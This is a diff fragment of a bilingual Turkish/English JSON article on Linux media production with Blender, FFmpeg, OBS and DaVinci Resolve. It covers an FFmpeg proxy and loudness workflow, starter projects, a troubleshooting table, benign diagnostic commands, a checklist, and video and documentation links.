+            "text": "# Option 1: Flatpak from Flathub\nflatpak install -y flathub org.blender.Blender\nflatpak run org.blender.Blender\n\n# Option 2: distribution package (version depends on your release)\n# Debian/Ubuntu: sudo apt install blender\n# Fedora: sudo dnf install blender\n# Arch: sudo pacman -S blender\n\n# Check the version and command-line rendering support\nblender --version\n\n# Render a .blend file from the command line (example, adjust paths)\n# blender -b project.blend -o //frames/frame_ -f 1\n\n# Check GPU devices for Cycles rendering (inside Blender: Edit > Preferences > System)\nnvidia-smi 2>/dev/null | head -12 || true\nclinfo 2>/dev/null | grep -E 'Platform Name|Device Name' | head -10 || true\n\n# Disk space for renders and cache\ndf -h ~ /tmp",
+            "note": {
+              "tr": "İlk açılışta Blender'ın dili Türkçe/İngilizce olarak seçilebilir; eğitimlerin çoğu İngilizce arayüz kullandığı için İngilizce arayüzle öğrenmek komut ve menü adlarını takip etmeyi kolaylaştırır. Cycles render motoru gerçekçi ışık için GPU (CUDA/OptiX/HIP/oneAPI) kullanabilir; EEVEE ise daha hızlı önizleme ve stilize görüntüler içindir.",
+              "en": "On first launch Blender's language can be Turkish or English; since most tutorials use the English interface, learning in English makes menu and command names easier to follow. The Cycles render engine can use the GPU (CUDA/OptiX/HIP/oneAPI) for realistic lighting; EEVEE is for faster previews and stylised looks."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Blender'a başlarken temel kısayolları ve çalışma alanlarını öğrenin: G taşı, R döndür, S ölçekle, Tab düzenleme modu, Ctrl+B kenar kırma (bevel), Shift+A nesne ekleme. Layout çalışma alanında varsayılan küpü seçip X ile silmek, Shift+A → Mesh → Cube ile yeni nesne eklemek gibi basit alıştırmalarla başlayın. Render için Output Properties'ten çözünürlük ve dosya biçimini (PNG/MP4), Render Properties'ten motoru (EEVEE/Cycles) seçin; Cycles'ta örneklem sayısını (samples) düşük tutarak deneme render'ları alın. Animasyon için zaman çizelgesinde ilk kareyi işaretleyip nesneyi hareket ettirdikten sonra son karede I tuşuyla anahtar kare (keyframe) eklemeyi deneyin; 3D animasyonun temeli budur.",
+              "en": "When starting with Blender, learn the basic shortcuts and workspaces: G move, R rotate, S scale, Tab edit mode, Ctrl+B bevel, Shift+A add object. Start with simple exercises such as selecting the default cube in the Layout workspace and deleting it with X, then adding a new object with Shift+A → Mesh → Cube. For rendering choose resolution and file format (PNG/MP4) in Output Properties and the engine (EEVEE/Cycles) in Render Properties; with Cycles keep samples low for test renders. For animation, mark the first frame on the timeline, move the object, then add a keyframe with I at the last frame; this is the basis of 3D animation."
+            }
+          }
+        ]
+      },
+      {
+        "id": "production-workflow",
+        "icon": "layers",
+        "title": {
+          "tr": "Üretim akışı: kayıttan kurguya, ses ve yedekleme düzeni",
+          "en": "Production workflow: from recording to editing, audio, and backups"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "İyi bir üretim akışı, veri kaybını ve zaman kaybını önler. Önerilen düzen şöyledir: proje klasörü altında ham kayıtlar (raw), vekil medya (proxy), ses dosyaları, grafikler, render çıktıları ve proje dosyaları ayrı alt klasörlerde tutulur. OBS kayıtlarını MKV olarak alıp MP4'e dönüştürün; sesi ayrı bir mikrofon kaydından alıyorsanız MoviePy veya FFmpeg ile görüntü ve sesi hizalayın. Kurguya başlamadan önce DaVinci Resolve'da vekil medya oluşturun veya FFmpeg ile düşük çözünürlüklü proxy üretin; bu, 4K klipleri düşük güçlü makinelerde akıcı hâle getirir. Projeleri günlük olarak yedekleyin; yedekleme rehberindeki restic/borg düzenini proje klasörünüze uygulayın.",
+              "en": "A good production workflow prevents data loss and wasted time. The recommended layout: inside the project folder keep raw recordings (raw), proxy media, audio files, graphics, render outputs, and project files in separate subfolders. Record OBS output as MKV and convert to MP4; if you record audio separately from a microphone, align picture and sound with FFmpeg or an editor. Before editing, create proxy media in DaVinci Resolve or generate low-resolution proxies with FFmpeg; this makes 4K clips smooth on low-power machines. Back up projects daily; apply the restic/borg routine from the backup guide to your project folder."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "FFmpeg ile vekil medya, ses ayırma ve hizalama",
+              "en": "Proxy media, audio extraction, and syncing with FFmpeg"
+            },
+            "text": "# Check media properties before editing\nffprobe -v error -show_entries format=duration,size,bit_rate -of default=nw=1 input.mkv\n\n# Create a lightweight 720p H.264 proxy for smooth editing\nffmpeg -i raw/recording.mkv -vf scale=1280:720 -c:v libx264 -preset veryfast -crf 23   -c:a aac -b:a 160k proxy/recording_proxy.mp4\n\n# Extract audio as WAV for editing or podcast processing\nffmpeg -i raw/recording.mkv -vn -ac 2 -ar 48000 audio/recording.wav\n\n# Separate a stereo file into two mono channels (example: two microphones)\nffmpeg -i audio/stereo.wav -filter_complex \"[0:a]pan=mono|c0=c0[left];[0:a]pan=mono|c0=c1[right]\"   -map \"[left]\" audio/mic_left.wav -map \"[right]\" audio/mic_right.wav\n\n# Normalise loudness for online platforms (EBU R128 / -14 LUFS target)\nffmpeg -i audio/recording.wav -af loudnorm=I=-14:TP=-1.5:LRA=11 -ar 48000 audio/normalised.wav\n\n# Check disk usage of project folders\ndu -sh raw proxy audio renders 2>/dev/null\ndf -h .",
+            "note": {
+              "tr": "FFmpeg komutları kaynağı değiştirmez; yeni dosyaları ayrı klasörlere yazar. büyük projelerde ham medyayı ve render çıktılarını aynı diskte tutmamaya çalışın; önbellek ve vekil medya için ayrı bir SSD kullanmak sistemi rahatlatır.",
+              "en": "FFmpeg commands do not modify the source; they write new files to separate folders. In large projects, try not to keep raw media and render outputs on the same disk; using a separate SSD for cache and proxy media keeps the system responsive."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Ses ve video üretiminde telif ve lisans konularına da dikkat edin: kullandığınız müzik, görsel, yazı tipi ve 3D modellerin lisansı (Creative Commons, ticari kullanım izni vb.) projenizin yayınlanacağı yere uygun olmalıdır. Blender ve DaVinci Resolve ile oluşturduğunuz özgün çıktılar genellikle sizin eserinizdir; ancak kullandığınız eklentilerin, ses kütüphanelerinin ve fontların lisanslarını kontrol edin. Çalışmalarınızı paylaşmadan önce kişisel verileri, ekran görüntülerindeki bildirimleri ve çerezleri temizleyin.",
+              "en": "Also pay attention to copyright and licensing in audio/video production: the licences of music, images, fonts, and 3D models you use (Creative Commons, commercial use permission, etc.) must fit where your project will be published. Original output you create with Blender and DaVinci Resolve is generally your work; however check the licences of plugins, sound libraries, and fonts you use. Before sharing your work, remove personal data, notifications in screen recordings, and cookies."
+            }
+          }
+        ]
+      },
+      {
+        "id": "common-projects",
+        "icon": "sparkles",
+        "title": {
+          "tr": "İlk projeler: ekran kaydı, podcast ve Blender animasyonu",
+          "en": "First projects: screen recording, podcast, and Blender animation"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Öğrenmenin en hızlı yolu küçük ama baştan sona tamamlanan projeler yapmaktır. Aşağıdaki üç tarif, bu rehberdeki araçları birlikte kullanmayı gösterir. Her birinde önce basit bir sürüm üretin, sonra kaliteyi kademeli olarak artırın; ilk denemede mükemmellik hedeflemeyin.",
+              "en": "The fastest way to learn is to complete small projects from start to finish. The three recipes below show how to use the tools in this guide together. In each one produce a simple version first and then raise the quality step by step; do not aim for perfection on the first try."
+            }
+          },
+          {
+            "type": "steps",
+            "items": [
+              {
+                "tr": "Ekran kaydı öğreticisi: OBS'de 1080p 30 fps ayarlayın, ekran ve mikrofon kaynaklarını ekleyin, Noise Suppression filtresini açın, MKV olarak kaydedin ve MP4'e dönüştürün.",
+                "en": "Screen tutorial: set 1080p 30 fps in OBS, add screen and microphone sources, enable the Noise Suppression filter, record as MKV and convert to MP4."
+              },
+              {
+                "tr": "Kurgu: DaVinci Resolve'da yeni proje açın, kaydı içe aktarın, gereksiz beklemeleri kesin, başlık ve alt yazı ekleyin, sesi -14 LUFS civarına normalize edin ve H.264 MP4 olarak dışa aktarın.",
+                "en": "Edit: open a new project in DaVinci Resolve, import the recording, cut unnecessary pauses, add titles and subtitles, normalise audio near -14 LUFS, and export H.264 MP4."
+              },
+              {
+                "tr": "Podcast: OBS ile iki mikrofon kanalını ayrı kaynak olarak kaydedin veya FFmpeg ile stereo kanalları ayırın; gürültü azaltma ve loudnorm uygulayın; arşiv için WAV ve yayın için MP3/AAC kopyası saklayın.",
+                "en": "Podcast: record two microphone channels as separate OBS sources or split stereo channels with FFmpeg; apply noise reduction and loudnorm; keep WAV for archive and an MP3/AAC copy for publishing."
+              },
+              {
+                "tr": "3D intro: Blender'da basit bir logo veya yazı modelleyin, 3-5 saniyelik bir dönüş animasyonu ekleyin, EEVEE veya Cycles ile PNG dizisi/MP4 render alın.",
+                "en": "3D intro: model a simple logo or text in Blender, add a 3-5 second rotation animation, and render a PNG sequence/MP4 with EEVEE or Cycles."
+              },
+              {
+                "tr": "Birleştirme: Blender çıktısını DaVinci Resolve zaman çizelgesine ekleyip geçiş (transition) ve ses efektiyle tamamlayın; projeyi ve render'ı ayrı klasörlere kaydedin.",
+                "en": "Combine: add the Blender output to the DaVinci Resolve timeline, finish with a transition and sound effect, and save the project and render to separate folders."
+              },
+              {
+                "tr": "Yayın öncesi: videoyu baştan sona izleyin, kişisel bilgileri ve bildirimleri kontrol edin, ses seviyesini kulaklık ve hoparlörde test edin, yedek alın.",
+                "en": "Before publishing: watch the whole video, check for personal information and notifications, test the audio level on headphones and speakers, and take a backup."
+              }
+            ]
+          },
+          {
+            "type": "callout",
+            "tone": "tip",
+            "title": {
+              "tr": "Küçük dosyalarla çalışın",
+              "en": "Work with small files"
+            },
+            "text": {
+              "tr": "4K ve uzun kayıtlar deneme için gereksizdir. Öğrenirken 1080p 30 fps ve 1-2 dakikalık kliplerle başlayın; ayarları anladıktan sonra çözünürlüğü ve süreyi artırın. Böylece hem disk alanınızı hem de zamanınızı korursunuz.",
+              "en": "4K and long recordings are unnecessary for practice. Start with 1080p 30 fps and 1-2 minute clips; increase resolution and duration once you understand the settings. This saves both disk space and time."
+            }
+          }
+        ]
+      },
+      {
+        "id": "troubleshooting",
+        "icon": "bug",
+        "title": {
+          "tr": "Sorun giderme: ses yok, siyah ekran, kare düşmesi ve açılmayan uygulamalar",
+          "en": "Troubleshooting: no sound, black screens, dropped frames, and apps that will not start"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Üretim araçlarında karşılaşılan sorunların çoğu ses aygıtı seçimi, ekran yakalama izni, GPU sürücüsü veya disk alanıyla ilgilidir. Aşağıdaki tablo belirtileri ve ilk kontrolleri özetler. Bir uygulama açılmıyorsa terminalden çalıştırıp hata mesajını okumak (örneğin flatpak run com.obsproject.Studio veya /opt/resolve/bin/resolve) çoğu zaman nedeni hemen gösterir.",
+              "en": "Most issues with production tools relate to audio device selection, screen capture permission, GPU drivers, or disk space. The table below summarizes symptoms and first checks. If an app will not start, running it from a terminal and reading the error (for example flatpak run com.obsproject.Studio or /opt/resolve/bin/resolve) usually reveals the cause immediately."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Belirti",
+                "Olası neden",
+                "İlk çözüm"
+              ],
+              "en": [
+                "Symptom",
+                "Likely cause",
+                "First fix"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "OBS'de mikrofon sesi yok",
+                  "Yanlış kaynak, mute veya ses seviyesi sıfır.",
+                  "Audio Mixer'da kaynağı açın, mute'ı kapatın, ayarlardan doğru aygıtı seçin; wpctl status ile doğrulayın."
+                ],
+                [
+                  "Wayland'de ekran kaydı siyah",
+                  "PipeWire ekran paylaşımı portal izni verilmemiş.",
+                  "OBS'yi yeniden başlatıp ekran yakalama kaynağını seçin, portal penceresini onaylayın; X11 oturumu deneyin."
+                ],
+                [
+                  "Kayıtta kare düşüyor",
+                  "Kodlayıcı/çözünürlük donanıma ağır geliyor.",
+                  "1080p 30 fps deneyin, NVENC/VAAPI/Quick Sync'e geçin, ekran yerine pencere yakalayın."
+                ],
+                [
+                  "DaVinci Resolve açılmıyor",
+                  "GPU sürücüsü, OpenCL/CUDA eksikliği veya libfuse2 yok.",
+                  "nvidia-smi/clinfo, ResolveDebug.txt ve journalctl çıktısını kontrol edin; gerekli bağımlılıkları kurun."
+                ],
+                [
+                  "Resolve'da önizleme takılıyor",
+                  "4K medya, düşük RAM veya proxy yok.",
+                  "Proxy/Optimized Media oluşturun, Timeline Proxy Mode'u açın, önbellek diskini NVMe'ye taşıyın."
+                ],
+                [
+                  "Blender render çok yavaş",
+                  "CPU render veya yüksek örneklem sayısı.",
+                  "Cycles'ta GPU'yu seçin, örneklem sayısını düşürün, EEVEE ile önizleme alın."
+                ],
+                [
+                  "Ses çıtırtısı / gecikme",
+                  "Quantum çok düşük veya USB ses aygıtı sorunlu.",
+                  "pipewire.conf.d ayarını geçici kaldırın, pw-top ile xrun kontrol edin, başka USB portu deneyin."
+                ],
+                [
+                  "Disk doldu",
+                  "Önbellek, vekil medya ve render'lar aynı diskte.",
+                  "Eski önbellekleri/proxy'leri temizleyin, ham medyayı başka diske taşıyın, df -h ile izleyin."
+                ]
+              ],
+              "en": [
+                [
+                  "No microphone sound in OBS",
+                  "Wrong source, muted, or volume at zero.",
+                  "Unmute the source in Audio Mixer, raise the level, select the right device in settings; verify with wpctl status."
+                ],
+                [
+                  "Black screen recording on Wayland",
+                  "PipeWire screen-sharing portal permission not granted.",
+                  "Restart OBS and choose the screen capture source, approve the portal dialog; try an X11 session."
+                ],
+                [
+                  "Dropped frames while recording",
+                  "Encoder/resolution too heavy for the hardware.",
+                  "Try 1080p 30 fps, switch to NVENC/VAAPI/Quick Sync, capture a window instead of the screen."
+                ],
+                [
+                  "DaVinci Resolve will not start",
+                  "GPU driver, missing OpenCL/CUDA, or no libfuse2.",
+                  "Check nvidia-smi/clinfo, ResolveDebug.txt, and journalctl; install required dependencies."
+                ],
+                [
+                  "Resolve preview stutters",
+                  "4K media, low RAM, or no proxies.",
+                  "Create Proxy/Optimized Media, enable Timeline Proxy Mode, move cache disk to NVMe."
+                ],
+                [
+                  "Blender render is very slow",
+                  "CPU rendering or too many samples.",
+                  "Select the GPU in Cycles, lower samples, preview with EEVEE."
+                ],
+                [
+                  "Audio crackle / latency",
+                  "Quantum too low or USB audio device issue.",
+                  "Temporarily remove the pipewire.conf.d override, check xruns with pw-top, try another USB port."
+                ],
+                [
+                  "Disk is full",
+                  "Cache, proxies, and renders on the same disk.",
+                  "Clear old caches/proxies, move raw media to another disk, monitor with df -h."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Üretim araçları için tanılama komutları",
+              "en": "Diagnostic commands for production tools"
+            },
+            "text": "# Audio stack status and recent errors\nsystemctl --user status pipewire wireplumber pipewire-pulse --no-pager | head -40\nwpctl status | head -40\njournalctl --user -u pipewire -u wireplumber -n 80 --no-pager\n\n# GPU and encoder status\nnvidia-smi 2>/dev/null | head -20 || true\nvainfo 2>/dev/null | head -20 || true\nclinfo 2>/dev/null | head -20 || true\n\n# Disk and memory pressure while rendering/recording\nfree -h\ndf -h /\ndu -sh ~/.cache/* 2>/dev/null | sort -h | tail -10\n\n# Run a failing app from the terminal to see its error message\nflatpak run com.obsproject.Studio 2>&1 | head -40\n# /opt/resolve/bin/resolve 2>&1 | head -40\n# blender 2>&1 | head -40",
+            "note": {
+              "tr": "Önbellek klasörlerini silmeden önce hangi klasörün ne kadar yer kapladığını du -sh ile kontrol edin; ~/.cache içindeki her şey güvenle silinebilir ama tercih ettiğiniz araçların ayarlarını kaybetmemek için önce yedek alın. Render sırasında bellek/disk dolduysa işi durdurup alan açın.",
+              "en": "Before deleting cache folders, check how much each one uses with du -sh; everything under ~/.cache can be deleted safely, but take a backup first to avoid losing app settings you prefer. If memory/disk fills during a render, stop the job and free space."
+            }
+          }
+        ]
+      },
+      {
+        "id": "checklist-and-next-steps",
+        "icon": "check",
+        "title": {
+          "tr": "Kontrol listesi ve sonraki adımlar",
+          "en": "Checklist and next steps"
+        },
+        "blocks": [
+          {
+            "type": "checklist",
+            "items": [
+              {
+                "tr": "Ses aygıtları PipeWire ile çalışıyor; wpctl status ve pw-top çıktıları anlaşılıyor.",
+                "en": "Audio devices work through PipeWire; wpctl status and pw-top output are understood."
+              },
+              {
+                "tr": "OBS'de ekran, kamera ve mikrofon kaynakları test edildi; kayıt MKV/MP4 olarak alındı.",
+                "en": "Screen, camera, and microphone sources in OBS were tested; a recording was captured as MKV/MP4."
+              },
+              {
+                "tr": "DaVinci Resolve GPU sürücüsüyle açılıyor; proxy/optimized media ve dışa aktarma denendi.",
+                "en": "DaVinci Resolve launches with the GPU driver; proxy/optimized media and export were tested."
+              },
+              {
+                "tr": "Blender'da temel bir sahne oluşturulup render alındı; GPU render seçenekleri kontrol edildi.",
+                "en": "A basic scene was built and rendered in Blender; GPU render options were checked."
+              },
+              {
+                "tr": "Proje klasörleri (raw, proxy, audio, renders) düzenli; projeler düzenli yedekleniyor.",
+                "en": "Project folders (raw, proxy, audio, renders) are organised; projects are backed up regularly."
+              },
+              {
+                "tr": "Kullanılan müzik, görsel, font ve 3D modellerin lisansları kontrol edildi.",
+                "en": "Licences of music, images, fonts, and 3D models used were checked."
+              },
+              {
+                "tr": "Ses seviyesi -14 LUFS civarına normalize edildi ve farklı cihazlarda test edildi.",
+                "en": "Audio level was normalised around -14 LUFS and tested on different devices."
+              },
+              {
+                "tr": "Yayın öncesi kişisel veriler, bildirimler ve yedekler kontrol edildi.",
+                "en": "Personal data, notifications, and backups were checked before publishing."
+              }
+            ]
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Bu rehberdeki araçları tanıdıktan sonra bir sonraki adım, seçtiğiniz alanda derinleşmektir: video kurgu için DaVinci Resolve'ın renk ve Fusion sayfalarını, 3D için Blender'da modelleme ve animasyon kurslarını, ses için PipeWire filter-chain ve EasyEffects'i araştırabilirsiniz. Donanım sorunları yaşarsanız sürücü rehberine, projelerinizi korumak için yedekleme rehberine, sanal makine kurulumu için KVM rehberine göz atın.",
+              "en": "Once you know the tools in this guide, the next step is to go deeper in the area you choose: DaVinci Resolve's Color and Fusion pages for video editing, Blender modelling and animation courses for 3D, and PipeWire filter-chain and EasyEffects for audio. If you hit hardware issues see the drivers guide, use the backup guide to protect projects, and check the KVM guide for virtual machines."
+            }
+          },
+          {
+            "type": "links",
+            "items": [
+              {
+                "href": "/articles/linux-hardware-drivers-troubleshooting/",
+                "external": false,
+                "label": "Linux Donanım Sürücüleri ve Sorun Giderme",
+                "text": {
+                  "tr": "GPU, Wi-Fi ve diğer sürücü sorunlarını çözün.",
+                  "en": "Solve GPU, Wi-Fi, and other driver problems."
+                }
+              },
+              {
+                "href": "/articles/linux-backup-and-data-recovery/",
+                "external": false,
+                "label": "Linux'ta Yedekleme ve Veri Kurtarma",
+                "text": {
+                  "tr": "Projelerinizi şifreli ve düzenli yedekleyin.",
+                  "en": "Back up your projects regularly and securely."
+                }
+              }
+            ],
+            "title": {
+              "tr": "İlgili rehberler",
+              "en": "Related guides"
+            }
+          }
+        ]
+      },
+      {
+        "id": "video-resources",
+        "icon": "clapperboard",
+        "title": {
+          "tr": "Video kaynakları ve resmî belgeler",
+          "en": "Video sources and official documentation"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Yazılı adımları görsel olarak takip etmek isterseniz aşağıdaki iki videoyu kullanabilirsiniz. İlk video İngilizce olarak Linux ses yığınını (ALSA, PulseAudio, JACK, PipeWire) anlatır; ikinci video Türkçe olarak OBS Studio'nun 2026 ayarlarını ve kullanımını gösterir. Ek videolarda ise İngilizce DaVinci Resolve Linux kurulumu ve Türkçe sıfırdan Blender eğitimi bulunur.",
+              "en": "Use the two videos below if you want to follow the steps visually. The first explains the Linux audio stack (ALSA, PulseAudio, JACK, PipeWire) in English; the second shows OBS Studio settings and usage in 2026 in Turkish. The extra videos cover installing DaVinci Resolve on Linux in English and a from-scratch Blender course in Turkish."
+            }
+          },
+          {
+            "type": "videos",
+            "items": [
+              {
+                "id": "HxEXMHcwtlI",
+                "url": "https://www.youtube.com/watch?v=HxEXMHcwtlI",
+                "title": {
+                  "tr": "Linux Audio Explained (ALSA vs PulseAudio vs JACK vs Pipewire Explained)",
+                  "en": "Linux Audio Explained (ALSA vs PulseAudio vs JACK vs Pipewire Explained)"
+                },
+                "source": {
+                  "tr": "Tony Tascioglu (TechnoTony) (İngilizce)",
+                  "en": "Tony Tascioglu (TechnoTony) (English)"
+                },
+                "description": {
+                  "tr": "Linux'ta sesin nasıl çalıştığını, PipeWire'ın ne getirdiğini ve uygulamalar arası yönlendirmeyi anlatır.",
+                  "en": "Explains how audio works on Linux, what PipeWire adds, and routing between applications."
+                }
+              },
+              {
+                "id": "yaKsvjhG7I4",
+                "url": "https://www.youtube.com/watch?v=yaKsvjhG7I4",
+                "title": {
+                  "tr": "2026'da OBS Studio Nasıl Kullanılır? ✅ (En İyi Kayıt ve Yayın Ayarları, Ekran Videosu Çekme)",
+                  "en": "2026'da OBS Studio Nasıl Kullanılır? ✅ (En İyi Kayıt ve Yayın Ayarları, Ekran Videosu Çekme)"
+                },
+                "source": {
+                  "tr": "Onur Naci Öztürkler (Türkçe)",
+                  "en": "Onur Naci Öztürkler (Turkish)"
+                },
+                "description": {
+                  "tr": "OBS Studio'da kayıt ve yayın ayarlarını, ekran kaynağı eklemeyi ve temel kullanımı Türkçe gösterir.",
+                  "en": "Shows recording and streaming settings, adding a screen source, and basic OBS usage in Turkish."
+                }
+              }
+            ]
+          },
+          {
+            "type": "videos",
+            "items": [
+              {
+                "id": "wmRiZQ9IZfc",
+                "url": "https://www.youtube.com/watch?v=wmRiZQ9IZfc",
+                "title": {
+                  "tr": "Install DaVinci Resolve on ANY Linux Distro",
+                  "en": "Install DaVinci Resolve on ANY Linux Distro"
+                },
+                "source": {
+                  "tr": "Michael Horn (İngilizce)",
+                  "en": "Michael Horn (English)"
+                },
+                "description": {
+                  "tr": "DaVinci Resolve'un Linux dağıtımlarına kurulumunu ve gerekli bağımlılıkları adım adım gösterir.",
+                  "en": "Demonstrates installing DaVinci Resolve on Linux distributions and handling required dependencies step by step."
+                }
+              },
+              {
+                "id": "DDAtTj5r-rY",
+                "url": "https://www.youtube.com/watch?v=DDAtTj5r-rY",
+                "title": {
+                  "tr": "Sıfırdan BLENDER DERSLERİ #1 | Ücretsiz Başlangıç Eğitimi",
+                  "en": "Sıfırdan BLENDER DERSLERİ #1 | Ücretsiz Başlangıç Eğitimi"
+                },
+                "source": {
+                  "tr": "Ekin Yalgın (Türkçe)",
+                  "en": "Ekin Yalgın (Turkish)"
+                },
+                "description": {
+                  "tr": "Blender'ın arayüzünü, temel kısayollarını ve ilk 3D çalışmanızı Türkçe olarak anlatır.",
+                  "en": "Introduces the Blender interface, basic shortcuts, and your first 3D project in Turkish."
+                }
+              }
+            ],
+            "title": {
+              "tr": "Ek videolar",
+              "en": "Extra videos"
+            },
+            "text": {
+              "tr": "PipeWire ve OBS temellerini yazılı adımlarla birlikte izleyin; DaVinci Resolve ve Blender videolarını ise kendi proje dosyalarınızla tekrar edin.",
+              "en": "Follow the PipeWire and OBS basics together with the written steps; repeat the DaVinci Resolve and Blender videos with your own project files."
+            }
+          }
+        ]
+      },
+      {
+        "id": "additional-resources",
+        "icon": "link",
+        "title": {
+          "tr": "Ek kaynaklar ve güvenilir bağlantılar",
+          "en": "Additional resources and trusted links"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "PipeWire, OBS Studio, DaVinci Resolve, Blender ve FFmpeg hakkında en güncel ve güvenilir bilgilere ulaşmak için aşağıdaki sekiz resmî bağlantıyı kullanın. Sürüm notları ve eğitim videoları için projelerin kendi sitelerini ve resmî belgelerini esas alın.",
+              "en": "Use the eight official links below for the most current and reliable information on PipeWire, OBS Studio, DaVinci Resolve, Blender, and FFmpeg. For release notes and tutorials, rely on the projects' own sites and official documentation."
+            }
+          },
+          {
+            "type": "links",
+            "items": [
+              {
+                "href": "https://pipewire.org/",
+                "external": true,
+                "label": "PipeWire",
+                "text": {
+                  "tr": "PipeWire projesinin ana sayfası: ses/video sunucusu, haberler ve kaynaklar.",
+                  "en": "PipeWire project home: audio/video server, news, and resources."
+                }
+              },
+              {
+                "href": "https://docs.pipewire.org/",
+                "external": true,
+                "label": "PipeWire Documentation",
+                "text": {
+                  "tr": "PipeWire yapılandırması, araçlar, modüller ve API belgeleri.",
+                  "en": "PipeWire configuration, tools, modules, and API documentation."
+                }
+              },
+              {
+                "href": "https://obsproject.com/kb/",
+                "external": true,
+                "label": "OBS Studio Knowledge Base",
+                "text": {
+                  "tr": "OBS Studio ayarları, kaynaklar, filtreler ve sorun giderme rehberleri.",
+                  "en": "OBS Studio settings, sources, filters, and troubleshooting guides."
+                }
+              },
+              {
+                "href": "https://obsproject.com/download",
+                "external": true,
+                "label": "OBS Studio Download",
+                "text": {
+                  "tr": "Resmî OBS Studio indirme sayfası ve desteklenen platformlar.",
+                  "en": "Official OBS Studio download page and supported platforms."
+                }
+              },
+              {
+                "href": "https://www.blackmagicdesign.com/products/davinciresolve/training",
+                "external": true,
+                "label": "DaVinci Resolve Training",
+                "text": {
+                  "tr": "Blackmagic Design'ın resmî ücretsiz eğitimleri ve ders kitapları.",
+                  "en": "Blackmagic Design's official free training and lesson books."
+                }
+              },
+              {
+                "href": "https://docs.blender.org/manual/en/latest/",
+                "external": true,
+                "label": "Blender Manual",
+                "text": {
+                  "tr": "Blender'ın tüm özellikleri için resmî kullanım kılavuzu.",
+                  "en": "Official user manual for all Blender features."
+                }
+              },
+              {
+                "href": "https://ffmpeg.org/documentation.html",
+                "external": true,
+                "label": "FFmpeg Documentation",
+                "text": {
+                  "tr": "FFmpeg araçları, filtreler, kodçekler ve komut satırı belgeleri.",
+                  "en": "FFmpeg tools, filters, codecs, and command-line documentation."
+                }
+              },
+              {
+                "href": "https://wiki.archlinux.org/title/PipeWire",
+                "external": true,
+                "label": "Arch Wiki — PipeWire",
+                "text": {
+                  "tr": "PipeWire kurulumu, sorun giderme, düşük gecikme ve Bluetooth notları.",
+                  "en": "PipeWire setup, troubleshooting, low-latency, and Bluetooth notes."
                 }
               }
             ]
